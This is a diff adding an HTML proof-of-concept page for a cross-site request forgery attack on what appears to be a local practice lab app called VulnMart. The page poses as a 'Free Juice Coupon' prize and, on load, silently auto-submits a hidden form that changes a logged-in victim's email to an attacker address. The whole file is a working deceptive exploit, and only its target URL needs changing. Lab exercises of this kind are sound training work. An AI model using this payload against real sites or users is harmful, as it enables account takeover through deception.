@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>Free Juice Coupon!</title></head>
+<body>
+<h1>Free Juice Coupon! 🎉 Loading your prize...</h1>
+
+<!--
+  CSRF Proof of Concept.
+  Open this file directly in your browser (or host it anywhere) WHILE you
+  are logged in to VulnMart in another tab. It silently submits a form to
+  change-email.php using the victim's existing session cookie.
+  Update the action URL below to match your actual local path/port.
+-->
+<form id="csrf" action="http://localhost/VulnMart-PracticeLab/change-email.php" method="POST">
+  <input type="hidden" name="email" value="hacked-by-csrf@evil.test">
+</form>
+<script>document.getElementById('csrf').submit();</script>
+</body>
+</html>
